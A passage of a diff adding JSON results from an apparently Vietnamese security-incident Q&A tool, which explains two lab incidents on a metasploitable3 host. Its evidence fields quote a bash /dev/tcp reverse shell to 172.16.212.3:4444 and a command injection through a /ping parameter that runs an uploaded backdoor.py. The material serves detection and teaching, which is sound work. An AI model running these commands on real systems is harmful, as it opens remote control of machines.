+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Chưa rõ câu hỏi liên quan thế nào tới sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404). Bạn có thể hỏi: Sự cố này là gì? · Nó nguy hiểm cỡ nào? · Kẻ tấn công vào bằng đường nào? · Giờ tôi nên làm gì?",
+     "intent": "plain.clarify",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "nhắn tin trực tuyến thì sao",
+  "total_s": 1.3,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.clarify"
+  ],
+  "conclusion": "Chưa rõ câu hỏi liên quan thế nào tới sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404). Bạn có thể hỏi: Sự cố này là gì? · Nó nguy hiểm cỡ nào? · Kẻ tấn công vào bằng đường nào? · Giờ tôi nên làm gì?",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.clarify"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "nhắn tin trực tuyến thì sao",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Chưa rõ câu hỏi liên quan thế nào tới sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404). Bạn có thể hỏi: Sự cố này là gì? · Nó nguy hiểm cỡ nào? · Kẻ tấn công vào bằng đường nào? · Giờ tôi nên làm gì?",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.clarify"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Chưa rõ câu hỏi liên quan thế nào tới sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404). Bạn có thể hỏi: Sự cố này là gì? · Nó nguy hiểm cỡ nào? · Kẻ tấn công vào bằng đường nào? · Giờ tôi nên làm gì?",
+     "intent": "plain.clarify",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "máy có dính virus không",
+  "total_s": 1.03,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.what"
+  ],
+  "conclusion": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa. Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.what"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ],
+    "pid": [
+     "2819"
+    ]
+   },
+   "question": "máy có dính virus không",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa. Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.what"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    },
+    {
+     "fact_id": "F8",
+     "certainty": "OBSERVED",
+     "statement": "Thời gian hoạt động: từ 02:16:24 đến 10:40:36 UTC ngày 24/12/2026.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "text": "Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ],
+      "pid": [
+       "2819"
+      ]
+     },
+     "fact_ids": [
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "N1"
+     ]
+    },
+    {
+     "text": "Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F8"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "mạng có bị gì lạ không",
+  "total_s": 1.03,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.what"
+  ],
+  "conclusion": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa. Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.what"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ],
+    "pid": [
+     "2819"
+    ]
+   },
+   "question": "mạng có bị gì lạ không",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa. Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.what"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    },
+    {
+     "fact_id": "F8",
+     "certainty": "OBSERVED",
+     "statement": "Thời gian hoạt động: từ 02:16:24 đến 10:40:36 UTC ngày 24/12/2026.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "text": "Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ],
+      "pid": [
+       "2819"
+      ]
+     },
+     "fact_ids": [
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "N1"
+     ]
+    },
+    {
+     "text": "Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F8"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "WEB",
+  "incident_id": "inc_a4bad2248c44",
+  "question": "Sự cố này là gì?",
+  "total_s": 1.04,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.what"
+  ],
+  "conclusion": "Máy chủ web bị xâm nhập và bị mở kênh điều khiển từ xa — trên máy metasploitable3-ub1404. Kẻ tấn công đã lợi dụng trang web để chạy lệnh trên máy, rồi cho máy tự kết nối ngược về máy của chúng (reverse shell) để điều khiển từ xa. Cụ thể: tiến trình python (PID 19569) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 17:24 ngày 21/12; lần gần nhất còn thấy là 17:37 ngày 21/12.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.what"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ],
+    "pid": [
+     "19569"
+    ]
+   },
+   "question": "Sự cố này là gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Máy chủ web bị xâm nhập và bị mở kênh điều khiển từ xa — trên máy metasploitable3-ub1404. Kẻ tấn công đã lợi dụng trang web để chạy lệnh trên máy, rồi cho máy tự kết nối ngược về máy của chúng (reverse shell) để điều khiển từ xa. Cụ thể: tiến trình python (PID 19569) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 17:24 ngày 21/12; lần gần nhất còn thấy là 17:37 ngày 21/12.",
+   "model_name": null,
+   "risk_score": {
+    "value": 100.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "critical",
+    "breakdown_source": "web_compromise_chain"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "F4",
+    "F5",
+    "F6",
+    "N1",
+    "N2",
+    "P1",
+    "P10",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "P6",
+    "P7",
+    "P8",
+    "P9",
+    "flow_25daffc7348b",
+    "inc_a4bad2248c44",
+    "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+    "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+    "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+    "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+    "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+    "proc_e0525ee926525ad370ee656be6678ea9968308f9",
+    "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+    "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b",
+    "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+   ],
+   "intent_nodes": [
+    "plain.what"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Upload file đáng ngờ",
+     "reason": "Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); chỉ xác nhận đã lưu, chưa xác nhận đã thực thi",
+     "rule_id": "suspicious_upload",
+     "contribution": 10.0,
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+     ]
+    },
+    {
+     "label": "Command Injection",
+     "reason": "/ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; kết quả thực thi: timeout",
+     "rule_id": "command_injection",
+     "contribution": 20.0,
+     "evidence_ids": [
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b"
+     ]
+    },
+    {
+     "label": "Web process sinh shell/interpreter bất thường",
+     "reason": "python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh",
+     "rule_id": "web_spawned_shell",
+     "contribution": 25.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8"
+     ]
+    },
+    {
+     "label": "Kết nối ra ngoài từ cây tiến trình (reverse shell/C2)",
+     "reason": "PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode); stdin/stdout gắn vào socket (shell tương tác qua mạng)",
+     "rule_id": "outbound_connection",
+     "contribution": 30.0,
+     "evidence_ids": [
+      "flow_25daffc7348b"
+     ]
+    },
+    {
+     "label": "Thực thi với quyền root (UID 0)",
+     "reason": "PID 19567 (sh) chạy với euid 0 (root)",
+     "rule_id": "privileged_execution",
+     "contribution": 15.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "web_compromise_chain",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 100.0/100, mức critical.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "fact_id": "F11",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 11 — PID 2906 /opt/larp-agent/venv/bin/python -u /opt/larp-agent/vulnerable_web/app.py (UID 0); PID 19567 /bin/sh -c ping -c 1 127.0.0.1;python /tmp/uploads/backdoor.py || python3 /tmp/uploads/bac (UID 0); PID 19568 ping -c 1 127.0.0.1 (UID 0); PID 19569 python /tmp/uploads/backdoor.py (UID 0); PID 19570 /bin/bash (UID 0) (và 6 tiến trình khác).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "P6",
+      "P7",
+      "P8",
+      "P9",
+      "P10"
+     ]
+    },
+    {
+     "fact_id": "F12",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 2 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:24:09 UTC ngày 21/12/2026); TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:24:09 UTC ngày 21/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1",
+      "N2"
+     ]
+    },
+    {
+     "fact_id": "F13",
+     "certainty": "OBSERVED",
+     "statement": "Thời gian hoạt động: từ 10:24:04 đến 10:37:21 UTC ngày 21/12/2026.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "chain_stage:auth_bypass"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Máy chủ web bị xâm nhập và bị mở kênh điều khiển từ xa — trên máy metasploitable3-ub1404. Kẻ tấn công đã lợi dụng trang web để chạy lệnh trên máy, rồi cho máy tự kết nối ngược về máy của chúng (reverse shell) để điều khiển từ xa.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "text": "Cụ thể: tiến trình python (PID 19569) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ],
+      "pid": [
+       "19569"
+      ]
+     },
+     "fact_ids": [
+      "F11",
+      "F12"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "P6",
+      "P7",
+      "P8",
+      "P9",
+      "P10",
+      "N1",
+      "N2"
+     ]
+    },
+    {
+     "text": "Phát hiện lúc 17:24 ngày 21/12; lần gần nhất còn thấy là 17:37 ngày 21/12.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F13"
+     ],
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "WEB",
+  "incident_id": "inc_a4bad2248c44",
+  "question": "Nó nguy hiểm cỡ nào?",
+  "total_s": 1.03,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.severity"
+  ],
+  "conclusion": "Mức Nghiêm trọng — điểm rủi ro 100/100. Vì: kẻ tấn công đã chạy được lệnh trên máy chủ web và có thể điều khiển máy từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập; tiến trình liên quan chạy với quyền cao nhất (root). Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.severity"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Nó nguy hiểm cỡ nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Mức Nghiêm trọng — điểm rủi ro 100/100. Vì: kẻ tấn công đã chạy được lệnh trên máy chủ web và có thể điều khiển máy từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập; tiến trình liên quan chạy với quyền cao nhất (root). Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+   "model_name": null,
+   "risk_score": {
+    "value": 100.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "critical",
+    "breakdown_source": "web_compromise_chain"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
